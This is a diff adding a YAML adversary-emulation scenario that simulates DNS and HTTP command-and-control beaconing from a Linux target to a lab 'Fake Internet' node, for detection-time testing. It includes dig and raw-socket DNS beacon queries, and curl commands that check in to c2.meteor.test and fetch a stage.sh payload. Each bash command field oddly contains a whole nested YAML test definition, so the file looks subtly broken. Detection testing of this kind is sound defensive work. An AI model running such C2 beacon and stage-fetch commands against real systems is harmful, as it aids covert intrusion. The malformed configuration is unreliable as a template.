@@ -1,0 +1,72 @@
+apiVersion: meteor.x-afe.org/v1alpha1
+kind: Scenario
+metadata:
+  name: airgapped-c2-fakeinet
+  description: Air-gapped C2 DNS beacon discovery and HTTP web protocol check-in chain targeting the local Fake Internet node
+  author: X-afe Community
+  license: MIT
+  mitre_tactics:
+    - Command and Control
+    - Discovery
+selectors:
+  target_linux:
+    role: target
+    os: linux
+steps:
+  - id: dns-c2-beacon-discovery
+    technique_id: T1071.004
+    art_test: "DNS C2 Beacon and TXT Command Query"
+    target_ref: target_linux
+    executor: bash
+    command: |
+      attack_technique: T1071.004
+      display_name: "Application Layer Protocol: DNS"
+      atomic_tests:
+        - name: "DNS C2 Beacon and TXT Command Query"
+          supported_platforms:
+            - linux
+          executor:
+            name: bash
+            command: |
+              if command -v dig >/dev/null 2>&1; then
+                dig @10.20.0.2 -p 5353 +time=3 +tries=1 beacon.c2.meteor.test A
+                dig @10.20.0.2 -p 5353 +time=3 +tries=1 cmd.c2.meteor.test TXT
+              else
+                python3 -c 'import socket; s=socket.socket(socket.AF_INET,socket.SOCK_DGRAM); s.settimeout(3); pkt=b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x06beacon\x02c2\x06meteor\x04test\x00\x00\x01\x00\x01"; s.sendto(pkt,("10.20.0.2",5353)); print(len(s.recvfrom(512)[0]))'
+              fi
+    delay_sec: 5
+    timeout_sec: 30
+  - id: http-c2-web-checkin
+    technique_id: T1071.001
+    art_test: "Web Protocols HTTP C2 Check-in and Stage Fetch"
+    target_ref: target_linux
+    executor: bash
+    command: |
+      attack_technique: T1071.001
+      display_name: "Application Layer Protocol: Web Protocols"
+      atomic_tests:
+        - name: "Web Protocols HTTP C2 Check-in and Stage Fetch"
+          supported_platforms:
+            - linux
+          executor:
+            name: bash
+            command: |
+              curl -fsS -H "Host: c2.meteor.test" -H "Content-Type: application/json" \
+                -A "Mozilla/5.0 (METEOR-C2-Beacon)" \
+                -d '{"agent":"target-linux","stage":"checkin"}' \
+                http://10.20.0.2:8080/api/v1/checkin
+              curl -fsS -H "Host: c2.meteor.test" http://10.20.0.2:8080/stage.sh
+    depends_on:
+      - dns-c2-beacon-discovery
+    delay_sec: 5
+    timeout_sec: 30
+expectations:
+  mttd_window_sec: 120
+  match_keys:
+    - target_ip
+    - mitre_technique_id
+    - time_window
+    - command_hash
+  expected_mitre_ids:
+    - T1071.004
+    - T1071.001
